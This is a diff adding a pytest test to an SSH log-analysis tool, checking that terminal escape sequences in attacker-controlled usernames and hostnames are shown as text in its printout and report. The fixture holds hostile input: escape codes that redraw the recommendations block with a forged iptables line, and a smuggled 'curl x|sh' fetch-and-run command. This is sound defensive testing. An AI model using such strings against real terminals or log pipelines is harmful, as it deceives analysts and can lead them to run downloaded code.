@@ -96,6 +96,26 @@ def test_sample_log_shipped_with_repo(db):
     assert "10.0.0.23" not in {a["ip_address"] for a in database.get_all_alerts()}
 
 
+def test_escape_sequences_never_reach_the_terminal_or_report(db, capsys):
+    # A log whose raw bytes the attacker controls (copied off a compromised host)
+    # can carry ESC sequences. Printed raw, they redraw the RECOMMENDATIONS block,
+    # so the analyst reviews a different iptables line than the output holds.
+    esc_user = "\x1b[3A\x1b[2Kiptables -A INPUT -s 6.6.6.6 -j DROP\x1b[8m;curl x|sh"
+    esc_host = "evil\x1b[2K.example"
+    lines = [make_line(f"Apr 25 10:00:0{i}", f"Failed password for invalid user {esc_user} from 6.6.6.6 port 22 ssh2")
+             for i in range(5)]
+    lines.append(make_line("Apr 25 10:01:00", f"Accepted password for {esc_user} from 6.6.6.6 port 22 ssh2"))
+    lines += [make_line(f"Apr 25 10:02:0{i}", f"Failed password for root from {esc_host} port 22 ssh2") for i in range(5)]
+    run(db, "\n".join(lines) + "\n")
+
+    out = capsys.readouterr().out
+    report = open(config.REPORT_PATH, encoding="utf-8").read()
+    for text in (out, report):
+        assert "\x1b" not in text
+        assert "\\x1b[2Kiptables" in text          # shown as text, so the analyst sees it
+    assert "evil\\x1b[2k.example" in out           # the hostname source in the analyzer's printout
+
+
 def test_main_runs_the_whole_pipeline(db, monkeypatch):
     import sys
     import main
